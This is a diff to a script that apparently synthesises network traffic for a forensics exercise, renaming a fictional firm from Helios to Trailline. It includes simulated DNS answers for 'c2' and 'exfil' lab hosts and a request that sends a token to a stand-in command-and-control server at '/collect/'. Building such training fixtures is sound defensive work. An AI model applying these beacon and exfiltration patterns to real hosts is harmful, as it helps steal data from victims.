@@ -76,7 +76,7 @@ def http_exchange(
     request = (
         f"{method} {path} HTTP/1.1\r\n"
         f"Host: {host}\r\n"
-        "User-Agent: HeliosFreight-Update/1.0\r\n"
+        "User-Agent: Trailline-Update/1.0\r\n"
         "Accept: */*\r\n"
         f"Content-Length: {len(request_body)}\r\n"
         "Connection: close\r\n"
@@ -129,7 +129,7 @@ def main() -> int:
 
     dns_answer("c2.ocrlab.example", C2_IP, start)
     dns_answer("intranet.ocrlab.example", NORMAL_IP, start + 0.2)
-    dns_answer("exfil.ocrlab.example", "helios-dmz", start + 0.4, txt=True)
+    dns_answer("exfil.ocrlab.example", "trailline-dmz", start + 0.4, txt=True)
 
     http_exchange(
         NORMAL_IP,
@@ -137,7 +137,7 @@ def main() -> int:
         "intranet.ocrlab.example",
         "/index.html",
         b"",
-        b'{"page":"helios-intranet"}',
+        b'{"page":"trailline-intranet"}',
         start + 0.5,
     )
 
@@ -145,7 +145,7 @@ def main() -> int:
         C2_IP,
         49153,
         "c2.ocrlab.example",
-        f"/collect/{TOKEN}?src=helios-dmz",
+        f"/collect/{TOKEN}?src=trailline-dmz",
         b"",
         b'{"status":"ok"}',
         start + 1.0,
